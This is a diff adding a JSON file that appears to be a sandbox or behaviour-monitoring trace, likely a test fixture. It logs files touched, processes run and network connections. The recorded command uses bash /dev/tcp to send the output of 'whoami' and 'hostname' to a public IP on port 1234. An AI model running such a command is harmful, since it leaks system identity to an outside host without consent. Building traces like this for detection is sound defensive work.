@@ -1,0 +1,141 @@
+{
+ "successful": true,
+ "timedOut": false,
+ "metadataRequests": [
+  "/etc/ld.so.preload",
+  "/etc/ld.so.cache",
+  "/usr/lib/x86_64-linux-gnu/libc.so.6",
+  "/usr/bin/bash",
+  "/usr/lib/x86_64-linux-gnu/libtinfo.so.6.3",
+  "/usr/lib/locale/locale-archive",
+  "/usr/lib/x86_64-linux-gnu/gconv/gconv-modules.cache",
+  "/usr/bin/whoami",
+  "/etc/nsswitch.conf",
+  "/etc/passwd",
+  "/usr/bin/hostname"
+ ],
+ "metadataMods": [],
+ "openRead": [],
+ "openWrite": [],
+ "read": [],
+ "write": [],
+ "rename": [],
+ "delete": [],
+ "create": [],
+ "runtime": 0.3897981643676758,
+ "privateHosts": [],
+ "localHosts": [],
+ "publicHosts": [
+  {
+   "addr": "20.2.24.224",
+   "port": 1234,
+   "sent": 28,
+   "recv": 0
+  }
+ ],
+ "elevatedExecs": [],
+ "lowerExecs": [
+  {
+   "cmd": "/usr/bin/bash",
+   "args": [
+    "bash",
+    "-c",
+    "exec 3<>/dev/tcp/20.2.24.224/1234; echo $(whoami)@$(hostname) >&3; exec 3>&-"
+   ],
+   "fds": {
+    "stdin": {
+     "fd": 0,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": true,
+     "write": false
+    },
+    "stdout": {
+     "fd": 1,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": false,
+     "write": true
+    },
+    "stderr": {
+     "fd": 2,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": false,
+     "write": true
+    }
+   },
+   "success": true
+  },
+  {
+   "cmd": "/usr/bin/whoami",
+   "args": [
+    "whoami"
+   ],
+   "fds": {
+    "stdin": {
+     "fd": 0,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": true,
+     "write": false
+    },
+    "stdout": {
+     "fd": 1,
+     "type": "pipe",
+     "id": "77535",
+     "end": "write",
+     "connid": "77535",
+     "connfd": 4
+    },
+    "stderr": {
+     "fd": 2,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": false,
+     "write": true
+    }
+   },
+   "success": true
+  },
+  {
+   "cmd": "/usr/bin/hostname",
+   "args": [
+    "hostname"
+   ],
+   "fds": {
+    "stdin": {
+     "fd": 0,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": true,
+     "write": false
+    },
+    "stdout": {
+     "fd": 1,
+     "type": "pipe",
+     "id": "77551",
+     "end": "write",
+     "connid": "77551",
+     "connfd": 4
+    },
+    "stderr": {
+     "fd": 2,
+     "type": "dev",
+     "path": "/dev/pts/0",
+     "read": false,
+     "write": true
+    }
+   },
+   "success": true
+  }
+ ],
+ "ruidroot": false,
+ "euidroot": false,
+ "rgidroot": false,
+ "egidroot": false,
+ "sendToKernel": false,
+ "recvFromKernel": false,
+ "sendToProcess": true,
+ "recvFromProcess": true
+}
